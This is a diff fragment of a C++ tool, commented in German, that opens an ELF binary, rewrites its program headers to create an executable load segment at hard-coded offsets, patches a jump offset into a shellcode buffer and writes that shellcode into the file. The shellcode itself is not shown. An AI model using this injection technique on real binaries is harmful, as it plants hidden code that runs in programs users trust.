@@ -34,14 +34,12 @@ int main(int argc, char * argv[]) {
 	uint32_t  offset_shellcode = offset_q;
 	uint32_t temp;
 	unsigned int precEntry = 0x5620;
-        temp = (entry_address + offset_shellcode + 5);
-        temp = temp - precEntry;
+    temp = (entry_address + offset_shellcode + 5);
+    temp = temp - precEntry;
 	temp = ~temp;
 	temp = temp + 1;
         memcpy(&shellcode[offset_q + 1], &temp, sizeof(temp));
 	printf("x86 OFFSSET: %x\n", temp);
-
-
     std::fstream file(argv[1],
                       std::ios::in | std::ios::out | std::ios::binary);
     if (!file) {
@@ -67,15 +65,16 @@ int main(int argc, char * argv[]) {
         std::cerr << "Not an ELF file\n";
         return 1;
     }
-
-
+   /**
+     *  Vergrößere den Programm-Header
+     */
     Elf64_Phdr  phdr[ehdr.e_phnum];
     file.seekp(ehdr.e_phoff + 2 * sizeof(Elf64_Phdr));
     file.read(reinterpret_cast<char*>(&phdr[0]), sizeof(phdr[0]));
 //     printf(" %x %x %x\n", phdr[0].p_offset, phdr[0].p_vaddr, phdr[0].p_paddr);
 //	phdr[7].p_align  = 0x1000;
   	
-        phdr[0].p_type = PT_LOAD;
+    phdr[0].p_type = PT_LOAD;
 	phdr[0].p_offset =  0x3000;
 	phdr[0].p_vaddr  =  0x3000;
 	phdr[0].p_paddr  =  0x3000;
@@ -84,11 +83,14 @@ int main(int argc, char * argv[]) {
 	phdr[0].p_flags  = PF_R | PF_X;
 	phdr[0].p_align  = 0x1000;  
 	file.write(reinterpret_cast<char*>(&phdr[0]), sizeof(phdr[0])); 
- 
-	 // Example: make the segment readable, writable, executable
+
+	/*
+	 *  Verschiebe den nächsten Programm-Header
+	 */
+	 
     file.seekp(ehdr.e_phoff + 3 * sizeof(Elf64_Phdr));
     file.read(reinterpret_cast<char*>(&phdr[0]), sizeof(phdr[0]));
-        phdr[0].p_type = PT_LOAD;
+    phdr[0].p_type = PT_LOAD;
 	phdr[0].p_offset =  0x1e061;
 	phdr[0].p_vaddr  =  0x1e061;
 	phdr[0].p_paddr  =  0x1e061;
@@ -97,10 +99,8 @@ int main(int argc, char * argv[]) {
 	phdr[0].p_flags  = PF_R;
 	phdr[0].p_align  = 0x1000;  
 	file.write(reinterpret_cast<char*>(&phdr[0]), sizeof(phdr[0]));
-        file.seekp(0x1cf81 + 16);
-        file.write(reinterpret_cast<char*>(shellcode), sizeof(shellcode));
-
-
+    file.seekp(0x1cf81 + 16);
+    file.write(reinterpret_cast<char*>(shellcode), sizeof(shellcode));
     /*
      *        Vergrößere den Text-Segment um 277 Bytes
      *      
